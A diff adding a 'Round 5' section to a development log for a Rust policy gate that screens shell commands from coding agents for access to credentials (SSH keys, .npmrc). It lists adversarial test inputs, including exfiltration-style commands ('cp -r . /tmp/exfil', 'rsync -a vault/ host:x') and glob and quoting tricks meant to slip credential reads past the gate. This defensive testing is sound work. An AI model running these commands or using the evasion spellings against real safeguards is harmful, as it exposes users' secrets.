@@ -760,3 +760,167 @@ Combining the engines' verdicts without an interface change, for example taking 
 - The real-disk test that needs a symlink (`round4_recursive_delete_…`) is `#[cfg(unix)]`.
 - Nothing else is platform-specific.
 - Linux was run by the orchestrator for round 3; round 4 is unrun.
+
+## Round 5
+
+This round reworks Codex review 4 (9 findings) and the orchestrator's Linux run of round 4: 1128 passed, 3 failed, 1 clippy error, and slow timings. It also applies D-182, which decides CR-P5-3 as option (b). Written by Opus 5.5.
+
+Under D-123 the worker ran only `cargo fmt --all` and `cargo check --workspace --tests`, which were clean with no warnings. **No test, clippy or timing was run.** Every timing claim below comes from reading the code, and the verification task has to measure it.
+
+### Commits
+
+| Commit | What |
+|---|---|
+| `d786aee` | Removes the protected-set cache; `SessionGate` takes no `PolicyEngine` (CR-P5-3 (b), D-182) |
+| `495bc3c` | Findings 3–6 (code and their tests) and the timing work |
+| `e05bf9f` | Finding 7's expectations; the fuzz generator (finding 6) |
+| *(this commit)* | this section |
+
+### The protected-set cache is removed (findings 1, 2, 8, 9)
+
+- **Cause:** round 4's `protected_set_cached` (with `Recording`, `CachedSet` and the stamps) didn't help the timings, and four findings were in it:
+  - 1: coarse timestamps hide a new SSH alias;
+  - 2: a transient failure was cached;
+  - 8: the stamping I/O and allocation were uncharged;
+  - 9: clippy's `type_complexity` on `CachedSet::key`.
+- **Fix:** the gate calls `v4::paths::sensitive::build_protected_set` on every call again, as in round 3 and on `dev`. All four findings go with the code, and so does the clippy error.
+- **Where the time was:** the fuzz test never used the cache. It runs `DefaultPolicy`, which uses a virtual resolver and builds no protected set, so its cost was the evaluation pipeline itself. See "Timing" below.
+
+### CR-P5-3, option (b) (D-182)
+
+- `SessionGate::new(config, ledger, rules)` and `SessionGate::with_budget_limits(config, ledger, rules, units, alloc_bytes)` no longer take a `PolicyEngine`.
+- The `SessionGate.policy` field and `evaluate_sync`'s unused `_policy` parameter are gone.
+- Every caller was updated:
+
+| File | Change |
+|---|---|
+| `crates/atrium-daemon/src/sessions.rs` | `SessionGate::new` without `self.policy` |
+| `crates/atrium-daemon/src/lib.rs` | `Inner.policy` field and its `DefaultPolicy`/`PolicyEngine` imports removed |
+| `crates/atrium-core/src/policy/{gate.rs,mod.rs}` | constructors, field, `evaluate`/`evaluate_sync` |
+| `crates/atrium-agents/tests/M1-28-followups.rs` | 5 calls, import |
+| `crates/atrium-agents/tests/claude_policy_e2e.rs`, `codex_policy_e2e.rs`, `gate_withdraw.rs` | 1 call each, import |
+| `crates/atrium-core/tests/adversarial_ledger.rs`, `gate_withdraw.rs`, `ledger.rs` | 1 call each, import |
+| `crates/atrium-core/tests/policy.rs` | 3 calls |
+| `crates/atrium-core/tests/common_adversarial/mod.rs` | 2 `new` calls, 1 `with_budget_limits` |
+
+- **`PolicyEngine` and `DefaultPolicy` stay.** The engine-level test tables call `DefaultPolicy::evaluate`, which is rev 4 over a virtual resolver:
+  - `tests/policy.rs:64`;
+  - `tests/common_adversarial/mod.rs:62` (`Env::eval_check`, used by `adversarial_policy`, `adversarial_m1_18`, `adversarial_regression`'s engine rows and `adversarial_fuzz`).
+- `PolicyEngine` is also named in `lib.rs`'s module table. Nothing in production uses either any more.
+
+### Review 4, findings 3–7
+
+3. **Call-wide hooks mixed units.**
+   - *Cause:* round 4 kept the hooks in call-wide sets keyed by spelling:
+     - `cat .npmrc` in `proj` turned `grep`'s pattern `.npmrc` back into a path;
+     - the canonical map gave `rm` the first unit's `link/subdir`.
+   - *Fix (`495bc3c`):* the hooks are per unit and per argv word.
+     - `Hooks::units` maps the exact model's effective argv, as text, to one `WordHook` per word: whether it's not a path, its glob provenance, its canonical paths and its glob matches.
+     - A `dev` unit takes the facts of the exact units whose argv reads like its effective argv (`seg.argv[k0..] == eff`). Identical argvs are merged conservatively: not a path only if all agree; provenance falls back to the text test if they differ; paths are unioned.
+     - Each `Use` records the argv word it came from (`words::Src`: the word itself, a value read out of it, or neither).
+     - A word with braces gets no hook, because brace expansion may move words.
+     - Canonical paths come from the unit's own words. Only a delete target that is not a word of its unit (`find … -exec rm -rf {} +`) takes the call-wide `by_word` paths.
+   - *Tests:*
+     - `adversarial_gate.rs::round5_hooks_are_per_unit_word_and_byte` (`SessionGate`, on disk): both cited lines Allow under FullAccess and aren't denied in Home; `grep .npmrc README.md; cat .npmrc` and `cat link/subdir; rm -rf link/subdir` stay denied.
+     - `dev/tests.rs::hooks_drop_non_path_operands_and_quoted_globs`.
+4. **Attached non-path flag values.**
+   - *Cause:* P3 gives a recognized flag word the role `Flag`, which had no hook. `dev`'s extraction then read the value as a path.
+   - *Fix (`495bc3c`):* `attached_value_role` (in `evaluate.rs`) reads P3's table (`tools::lookup`, `flag_long`, `flag_short`) the way P3 parses the word:
+     - `--name=value`;
+     - the rest of a short cluster after its first value-taking letter.
+   - A `Flag` word is not a path when that value's role is Pattern, ArchiveMember, Ref or Text. Values derived from the word (`Src::FromArgv`) follow it.
+   - Three cases keep `dev`'s reading:
+     - a destination, program file or code value (`cp -t<home>/.ssh x`);
+     - a cluster of plain flags;
+     - a flag the table doesn't list.
+   - An attached path value (`grep -f.npmrc`) already has the role `Path`.
+   - *Tests:* the same gate test (`--regexp=.npmrc`, `-e.npmrc`, `-ie.npmrc` allowed; `-f.npmrc` and `cp -t…/.ssh` denied), and the dev unit test.
+5. **Mixed quoting.**
+   - *Cause:* provenance was one flag per word.
+   - *Fix (`495bc3c`):* `word_glob` reads provenance per byte:
+     - no quoted glob byte: `dev`'s text test;
+     - all quoted: a literal name;
+     - mixed: a pattern where each quoted or escaped `*?[]\` is backslash-escaped (`'.npmr?'*` becomes `.npmr\?*`).
+   - `Ctx::check` resolves the escaped pattern against the same directory as the use's path and runs `glob_hit` on it.
+   - *Tests:* the gate test, with `.npmr?notes` beside `.npmrc`: `cat '.npmr?'*`, `cat ".npmr?"*` and `cat .npmr\?*` Allow under FullAccess, while `cat .npmr?` and `cat '.np'mr?` are denied. Also the dev unit test.
+6. **The tree-prefix matcher invented hits.**
+   - *Cause:* round 4's `tree_glob_hit` matched a glob's leading components against the trees with no filesystem.
+   - *Fix (`495bc3c`):* `Sensitive::tree_match_hit` applies `dev`'s gate `in_trees` rule. A match counts if it is in a tree, where a tree's own folder counts only for a walking reader. For a walking reader, a match also counts if it holds a credential tree or a linked folder. `ls` is skipped. The rule runs over **established filesystem matches**:
+     - **P2's matches** for a word the exact model reads (`ExpandedFrom { source: Operand }`, not variant-only, without the literal no-match fallback);
+     - **P2's expansion** on the call's resolver (`P2Expand`, through `paths::expand_shell_glob`) for a glob the exact model has no reading of: braces, variables, or a value read out of a flag. `dev`'s gate expanded those on disk too (`expand_glob`). Without this, `cat ~/{u..w}ault/*/id_work` (round 7) would lose `dev`'s HardDeny, because an unquoted `{` is outside P1's model, so P2 never expands it.
+   - `dev`'s probe matching and literal prefix (`glob_hit`) are unchanged. `ShellGlob::reaches` is removed.
+   - *Tests:*
+     - `adversarial_gate.rs::round5_globs_in_a_protected_trees_folders_are_hits_on_disk`: six spellings with wildcards in the tree's folders are denied in Home and FullAccess. `~/.local/sh?re/atrium/missing` and `~/.local/sh?re/atrium-other/atrium.db` Allow under FullAccess.
+     - `dev/tests.rs::glob_tree_hits_need_established_matches`.
+7. **Linked-folder expectations.**
+   - *Cause:* round 4's test migrations expected Ask (D-141) for walkers reaching the folder linked from `~/.ssh` through an ancestor. D-141 only leaves those tools out of §5's exact Search model. It doesn't cancel §2's best-effort pass, and `dev`'s restored matching (D-178) hard-denies them.
+   - *Fix (`e05bf9f`), restoring `dev`'s verdicts at `5c4d154f` with §2/D-178 cited in the tests:*
+     - `round_5_blocker_1_…`: `find . -type f -exec cat {} +`, `tar czf /tmp/x.tgz .` and `cp -r . /tmp/exfil` are denied everywhere from both folders. The eight ancestor rows (`cp -R vault /tmp/exfil`, `rsync -a vault/ host:x`, …) move back into the deny list.
+     - `round_6_items_1_and_2_…`: `cp -r`, `tar czf /tmp/x.tgz` and `find` on `~/v*`, `~/*` and `~/{vault,x}` are denied everywhere. The braces are hit by the restored `reaches_linked_ssh_dir`; the globs by finding 6's `in_trees` over P2's matches.
+   - *Kept as they were, with the reason in the test:*
+     - **`ag x`, `ack x`, `find -type f` and the `find`/`ag`/`ack` reader table from `vault`** still ask in Home. `dev` denied them only through its gate's on-disk `links_below` walk, which is not §2's matching. No word of theirs names `vault` or a folder holding the link, and §5's S8 doesn't model them (D-141).
+     - **The variant-only `**` rows** (`~/**/id_work`, `./**/id_work`) stay Unread, as the review asked ("preserve genuine variant-only cases").
+
+### The three failing tests
+
+| Test | Cause | Fix |
+|---|---|---|
+| `adversarial_fuzz::random_spellings_of_sensitive_paths_are_always_hard_denied` | Time: 64.58 s on Linux against a 40 s limit (see Timing). Finding 6 adds a second cause: with the prefix matcher gone, a wildcard in a tree's own folder names (`~/.local/sh?re/atrium/atrium.db`) is no hit on this virtual engine. `dev` ignored this test for that reason (M1-13 finding 11). | Timing work below. The generator places wildcards only where §2's matching reaches without the disk (`tree_components`): anywhere in a credential file's own path (`dev`'s probe for that file), and below a tree's folders (literal prefix). The on-disk spellings run in `round5_globs_in_a_protected_trees_folders_are_hits_on_disk`. **This changes an un-ignored test's inputs, so the driver should confirm it** (the brief, on the tests ignored on `dev`: "each get their rev 4 verdict and run"). |
+| `adversarial_regression::round_5_blocker_1_…` | finding 7 | finding 7 |
+| `adversarial_regression::round_6_items_1_and_2_…` | finding 7 | finding 7 |
+
+### Timing
+
+Round 4 on Linux: dev policy 12.04 s, fuzz 64.58 s (fails), regression 18.02 s, m1_18 7.12 s, gate 3.02 s, ordinary 1.20 s, ledger 1.88 s, properties 19.66 s. `dev` on Linux: 5.58, 25.34, 2.16, 0.94, 0.15, 0.31, 0.25.
+
+**Where the time goes, by reading.** The fuzz test runs 90,000 evaluations through `DefaultPolicy`, with no filesystem and no protected-set build. Each one runs:
+- P1 (exact lexing and unwrapping, plus the tolerant lexer);
+- P3 (classification per unit);
+- P2 on the virtual resolver;
+- the restored `dev` pass **twice**: on the raw text, then again on P1's tolerant units;
+- rules and Home eligibility.
+
+`dev`'s 25 s was one pass of its analysis plus its gate, so two restored passes alone are near `dev`'s whole cost. Inside each pass, several costs were paid per use or per call, where `dev` paid them once:
+- `glob_hit` rebuilt the ~70-string probe list and compiled the `globset` matchers on every glob use;
+- `is_or_contains` rebuilt a ~60-string list per unknown token;
+- `Ctx::check` ran `base(name).into_owned()` and a `(String, String)` key allocation per use;
+- `recursive_reader` and `tree_walker` ran over the whole unit per use;
+- `lower()` (the rev 4 fold) ran 3–4 times per path.
+
+Nothing found was quadratic beyond `dev`'s own bounds.
+
+**Changes, what each saves, and why it is safe:**
+
+1. **Units the raw pass already checked in full aren't analysed again** (`dev/mod.rs`, `RawUnits`).
+   - *Saves:* for a P1 unit that reads exactly like a unit of a finished raw-text analysis (same assignments, argv, redirects, effective argv and other readings) and isn't in a pipeline, the second analysis (walk, uses, checks). For ordinary lines that is all of the P1 pass, which is most of the second `dev` pass.
+   - *Safe:*
+     - P1's units are read with `WalkOpts::fixed_cwd`, which checks only the words that don't depend on the directory (absolute, `~`/`$HOME`), each resolved to the same path from any directory.
+     - The raw analysis already ran every check on those words, with the same roles (from the same effective argv) and the same hooks (looked up by the effective argv). It also checked more: relative words, and delete targets from every directory.
+     - Per-unit checks (privilege, disk, credential commands, force push) read only the unit.
+     - The one check that reads other units, pipe-to-shell, is why units in a pipeline (`pipe`, `piped`, `grouped`) are always analysed again.
+     - An overflowing or exhausted raw analysis covers nothing.
+     - The check still runs "on every unit the lexer produced" (§2): a skipped unit was checked, as the same unit.
+2. **`Sensitive` builds its lists once per call** (`probes`, `ancestors` in `OnceCell`s).
+   - *Saves:* ~70 `format!`s per glob use and ~60 per unknown-token check, plus `hit(probe)` per probe per glob, since each probe now carries its hit.
+   - *Safe:* each list is a fixed function of `Sensitive`'s fields. It is charged when built, as before (§8). A list cut short by the budget isn't kept, and the budget is sticky.
+3. **`glob_hit` remembers its answer per folded pattern and role** (`glob_memo`).
+   - *Saves:* compiling the `globset` matchers (the costliest step) again when the raw pass and P1's units name the same glob, or one word repeats.
+   - *Safe:* the literal-prefix and probe answer is a function of `(pattern, role)` and `Sensitive`. Only answers computed in full are kept. A hit is still recorded only while the budget isn't spent (`Hits`).
+4. **Fold once, per unit once** (`Ctx::check`, `UnitFacts`).
+   - *Saves:* per path, the 3–4 folds become one (`hit_folded`, `is_ssh_dir_folded`, `glob_hit_folded`, `ssh_linked_reach` share it). Per use, the walker and lister tests and the hook lookup become one per unit. The per-use `(name, word)` allocation is gone.
+   - *Safe:* the same functions on the same inputs. `is_home_or_ancestor` reads `Sensitive::home`, which is `lower(home)`.
+5. **The cache is removed** (above). It never served the fuzz test, and on the gate it saved one protected-set build per call. The gate test suites (gate, ledger, regression's gate rows) pay that again, as in round 3.
+
+**Expected effect, unmeasured.** Change 1 removes most of the second restored pass on the fuzz's lines (only the `echo x |` noise and its pipelines stay). Changes 2–4 cut repeated work in both passes. Whether the fuzz test is now under 40 s on Linux and macOS must be measured. If it isn't, the remaining costs are P1's two lexers and P3, which this round didn't change.
+
+### Changes to P1, P2 and P3 files (D-176 item 4)
+
+None. The best-effort pass calls P2's existing `paths::expand_shell_glob` and reads P3's table through `tools::lookup`, `flag_long` and `flag_short`, all existing `pub(crate)` functions.
+
+### Cfg audit
+
+- The cache's `#[cfg(unix)]` code is gone.
+- The new gate tests are in `adversarial_gate.rs`, which already needs unix (`std::os::unix::fs::symlink`). Both targets are unix.
+- They create a file named `.npmr?notes`, which is valid on APFS and ext4.
+- The row `cat ~/.LOCAL/sh*/…` was left out: it matches only on a case-insensitive filesystem.
+- Nothing else is platform-specific.
